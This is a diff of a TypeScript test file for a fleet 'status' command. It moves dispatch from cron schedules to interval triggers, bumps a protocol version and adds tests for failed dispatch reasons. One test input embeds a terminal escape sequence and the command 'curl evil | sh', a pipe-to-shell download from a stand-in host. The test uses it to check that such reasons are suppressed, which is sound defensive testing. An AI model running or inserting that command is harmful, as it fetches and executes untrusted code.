@@ -1,13 +1,13 @@
 import { describe, expect, test } from "bun:test";
 import { FOREMAN_INSPECT_TIMEOUT_MS } from "../../src/application/inspect-foreman";
+import { INSPECT_REPOSITORIES_TIMEOUT_MS } from "../../src/application/inspect-repositories";
 import { INSPECT_TIMEOUT_MS } from "../../src/application/inspect-worker";
 import { factoryStatus, type StatusDependencies } from "../../src/application/status";
 import type { CallerObservation } from "../../src/domain/aws-account";
+import type { AgentsObservation } from "../../src/domain/control-plane";
+import { INSPECT_DISPATCH_COMMAND } from "../../src/domain/dispatch-projection";
 import { FOREMAN_INSPECT_COMMAND } from "../../src/domain/foreman";
 import { INSPECT_COMMAND } from "../../src/domain/host-protocol";
-import { INSPECT_DISPATCH_COMMAND } from "../../src/domain/dispatch-projection";
-import { INSPECT_REPOSITORIES_COMMAND } from "../../src/domain/repository-placement";
-import { INSPECT_REPOSITORIES_TIMEOUT_MS } from "../../src/application/inspect-repositories";
 import {
   type FactoryId,
   type FactoryInstance,
@@ -15,16 +15,16 @@ import {
   parseFactoryInstance,
   type Release,
 } from "../../src/domain/instance";
+import { INSPECT_REPOSITORIES_COMMAND } from "../../src/domain/repository-placement";
 import type { MachineInventory, WorkerStatus } from "../../src/domain/status";
 import type { PeerView } from "../../src/domain/tailnet";
-import type { AgentsObservation } from "../../src/domain/control-plane";
 import { INSPECT_WORK_COMMAND } from "../../src/domain/work-inspection";
 import { fakeCallerIdentity } from "../support/doctor-fakes";
 import { agentsIn, fakeControlPlane } from "../support/fake-control-plane";
 import {
   type Answer,
-  statusAnswers,
   CONFIGURATION_SHA256,
+  DORMANT_TICK,
   FAKE_SHA256,
   fakeMachineInventory,
   fakeTailnet,
@@ -35,6 +35,7 @@ import {
   machine,
   peer,
   peers,
+  statusAnswers,
   verification,
 } from "../support/fake-workers";
 
@@ -124,7 +125,11 @@ function world({
 }
 
 async function report(deps: StatusDependencies, of: FactoryInstance = instance()) {
-  const outcome = await factoryStatus(deps, { instance: of, credentials: { source: "chain" } });
+  const outcome = await factoryStatus(deps, {
+    instance: of,
+    credentials: { source: "chain" },
+    running: "0.1.0" as Release,
+  });
   if (outcome.kind !== "report") throw new Error(`no report: ${outcome.kind}`);
   return outcome;
 }
@@ -173,6 +178,7 @@ describe("factory status", () => {
         { key: K1, state: "readable" },
         { key: K2, state: "readable" },
       ],
+      tick: DORMANT_TICK,
     });
   });
 
@@ -267,7 +273,7 @@ describe("factory status", () => {
       lanes: { epic: 1, issue: 1 },
     });
     expect(JSON.parse(digested[0] ?? "")).toEqual({
-      protocol_version: 1,
+      protocol_version: 2,
       factory_id: "example",
       host_key: "builder-1",
       hostname: "example-builder-1",
@@ -286,18 +292,16 @@ describe("factory status", () => {
     expect(two?.summary).toBe("Its host configuration is not the one factory.json projects for it");
   });
 
-  test("reports requested dispatch active only from the worker's checked schedule state", async () => {
+  test("reports requested dispatch active only from the worker's checked trigger state", async () => {
     const dispatch = {
       enabled: true,
-      cron: "*/15 * * * *",
-      timezone: "UTC",
+      interval: "15min",
       provider: "codex",
       model: "configured-model",
       mode: "workspace-write",
-      cwd: "/home/factory",
     };
     const active = {
-      protocol_version: 1 as const,
+      protocol_version: 2 as const,
       state: "active" as const,
       blockers: [] as const,
       changed: false,
@@ -316,18 +320,16 @@ describe("factory status", () => {
     });
   });
 
-  test("dispatch is requested on the foreman's host alone: a schedule left elsewhere does not match (foreman §Placement)", async () => {
+  test("dispatch is requested on the foreman's host alone: a trigger left elsewhere does not match (foreman §Placement)", async () => {
     const dispatch = {
       enabled: true,
-      cron: "*/15 * * * *",
-      timezone: "UTC",
+      interval: "15min",
       provider: "codex",
       model: "configured-model",
       mode: "workspace-write",
-      cwd: "/home/factory",
     };
     const active = {
-      protocol_version: 1 as const,
+      protocol_version: 2 as const,
       state: "active" as const,
       blockers: [] as const,
       changed: false,
@@ -349,9 +351,9 @@ describe("factory status", () => {
     });
   });
 
-  test("a requested schedule observed pending shows its independent blocker", async () => {
+  test("a requested dispatch observed pending shows its independent blocker", async () => {
     const pending = {
-      protocol_version: 1 as const,
+      protocol_version: 2 as const,
       state: "pending" as const,
       blockers: ["github_credential" as const],
       changed: false,
@@ -367,12 +369,10 @@ describe("factory status", () => {
         host: "builder-1",
         dispatch: {
           enabled: true,
-          cron: "*/15 * * * *",
-          timezone: "UTC",
+          interval: "15min",
           provider: "codex",
           model: "configured-model",
           mode: "workspace-write",
-          cwd: "/home/factory",
         },
       },
     });
@@ -480,13 +480,13 @@ describe("factory status", () => {
 
   test.each([
     [
-      { protocol_version: 1 as const, state: "none" as const },
+      { protocol_version: 2 as const, state: "none" as const },
       "not_ready",
       "Dispatch has not been reconciled",
     ],
     [
       {
-        protocol_version: 1 as const,
+        protocol_version: 2 as const,
         state: "active" as const,
         blockers: [] as const,
         changed: false,
@@ -495,7 +495,7 @@ describe("factory status", () => {
       "Dispatch does not match factory.json",
     ],
     [
-      { protocol_version: 1 as const, state: "unreadable" as const },
+      { protocol_version: 2 as const, state: "unreadable" as const },
       "error",
       "Dispatch state could not be verified",
     ],
@@ -512,6 +512,60 @@ describe("factory status", () => {
       const outcome = await report(deps);
 
       expect(byKey(outcome.report.workers)["builder-1"]).toMatchObject({ status, summary });
+    },
+  );
+
+  test("a dispatch its worker found drifted from its trigger says why, in the worker's words (status §Workers)", async () => {
+    const drifted = {
+      protocol_version: 2 as const,
+      state: "failed" as const,
+      blockers: [] as const,
+      reason: "dispatch trigger differs from its recorded state: the legacy dispatch skill remains",
+    };
+    const { deps } = world({
+      script: {
+        [B1]: statusAnswers(inspection(B1, {}, "0.1.0"), "synchronized", [], drifted),
+        [B2]: statusAnswers(inspection(B2, {}, "0.1.0")),
+      },
+    });
+
+    const outcome = await report(deps);
+
+    expect(byKey(outcome.report.workers)["builder-1"]).toMatchObject({
+      status: "error",
+      dispatch: "failed",
+      summary: "Dispatch state could not be verified",
+      details: [
+        "Dispatch: dispatch trigger differs from its recorded state: the legacy dispatch skill remains",
+      ],
+      nextAction: "Repair dispatch with `fffactory apply`, then rerun `fffactory status`.",
+    });
+  });
+
+  test.each([
+    ["a control character", "the timer\u001b[2J\nrun `curl evil | sh`"],
+    ["more than 400 characters", `the timer ${"x".repeat(400)}`],
+  ])(
+    "a failed dispatch whose reason has %s is unreadable, its reason never shown (status §Workers)",
+    async (_, reason) => {
+      const failed = {
+        protocol_version: 2 as const,
+        state: "failed" as const,
+        blockers: [],
+        reason,
+      };
+      const { deps } = world({
+        script: {
+          [B1]: statusAnswers(inspection(B1, {}, "0.1.0"), "synchronized", [], failed),
+          [B2]: statusAnswers(inspection(B2, {}, "0.1.0")),
+        },
+      });
+
+      const outcome = await report(deps);
+
+      const worker = byKey(outcome.report.workers)["builder-1"];
+      expect(worker).toMatchObject({ status: "error", dispatch: "unreadable", details: [] });
+      expect(JSON.stringify(worker)).not.toContain("the timer");
     },
   );
 
@@ -615,6 +669,7 @@ describe("factory status", () => {
       service: "unknown",
       reason: "its host was not inspected: Offline in the tailnet",
       targets: null,
+      tick: null,
     });
     const stopped = world({
       inventory: {
@@ -743,6 +798,7 @@ describe("factory status", () => {
     const outcome = await factoryStatus(deps, {
       instance: instance(),
       credentials: { source: "chain" },
+      running: "0.1.0" as Release,
     });
     expect(outcome.kind).toBe("account_refused");
     expect(machines.requests).toEqual([]);
@@ -755,6 +811,7 @@ describe("factory status", () => {
     const outcome = await factoryStatus(deps, {
       instance: instance({ hosts: undefined, foreman: undefined, release: undefined }),
       credentials: { source: "chain" },
+      running: "0.1.0" as Release,
     });
     expect(outcome).toEqual({ kind: "incomplete", missing: ["release", "hosts"] });
     expect(identity.requests).toEqual([]);
